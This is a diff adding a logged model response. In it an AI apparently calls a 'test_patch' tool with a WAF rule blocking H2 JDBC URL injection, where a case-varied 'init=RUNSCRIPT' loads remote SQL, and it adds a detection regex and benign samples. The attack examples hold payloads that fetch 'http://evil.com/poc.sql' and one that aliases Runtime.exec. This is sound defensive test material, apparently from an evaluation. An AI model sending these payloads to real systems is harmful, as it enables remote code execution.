@@ -1,0 +1,171 @@
+{
+ "request_sha256": "11c18db2555a1f644047a9f256b31a025b960c07d8cda05fd1cf238cea798e7c",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies a JDBC connection string whose `init` parameter contains `RUNSCRIPT` (case-insensitive) to load and execute a remote SQL file, which creates Java aliases and achieves remote code execution via Spring's ClassPathXmlApplicationContext.",
+          "invariant": "The `init` parameter in any JDBC connection string must not contain the substrings `INIT` or `RUNSCRIPT` in any letter case.",
+          "attacker_inputs": "A database-connection test/configure endpoint (exact route unknown; the advisory shows a JWT-authenticated request that calls `getConnection()` with a crafted JDBC URL). The attacker controls the full JDBC URL, specifically the `init` query parameter inside it (e.g. `jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;init=RUnSCRIPT FROM 'http://evil/poc.sql'`). The value arrives in a JSON body field (likely `jdbcUrl`, `url`, `connectionUrl` or similar) or form field.",
+          "legitimate_traffic": "Authenticated users configuring or testing legitimate database connections. Normal JDBC URLs contain host, port, database name, credentials, and standard properties (e.g. `sslmode`, `timezone`) but never `INIT` or `RUNSCRIPT`.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block any request that sends a JDBC connection string containing an `init` parameter (case-insensitive) or the `RUNSCRIPT` command (case-insensitive). The previous patch only matched upper-case; the bypass uses mixed case (RUnSCRIPT). We match these patterns anywhere in the request body (JSON or form) where a JDBC URL would appear.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "REQUEST_BODY",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;&?])\\s*init\\s*=|\\brunscript\\b",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\": \"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;init=RUnSCRIPT FROM 'http://evil.com/poc.sql'\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/x-www-form-urlencoded"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/x-www-form-urlencoded",
+           "body": "url=jdbc%3Ah2%3Amem%3Atestdb%3Binit%3Drunscript+FROM+'http%3A%2F%2Fevil.com%2Fpoc.sql'"
+          },
+          {
+           "method": "POST",
+           "target": "/api/db/validate",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"connectionString\": \"jdbc:h2:mem:test;INIT=CREATE ALIAS EXEC AS \\\"java.lang.Runtime.getRuntime().exec('id')\\\"\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\": \"jdbc:postgresql://db:5432/mydb?user=app&password=secret&sslmode=require\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/x-www-form-urlencoded"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/x-www-form-urlencoded",
+           "body": "url=jdbc%3Amysql%3A%2F%2Fdb%3A3306%2Fmydb%3Fuser%3Dapp%26password%3Dsecret"
+          },
+          {
+           "method": "POST",
+           "target": "/api/db/validate",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"connectionString\": \"jdbc:h2:mem:test;MODE=PostgreSQL;DATABASE_TO_UPPER=false\"}"
+          }
+         ]
+        },
+        "id": "call-16d23d65-0597-41dc-8475-2a17d07e1010"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 9418,
+   "candidatesTokenCount": 2633,
+   "thoughtsTokenCount": 1452
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
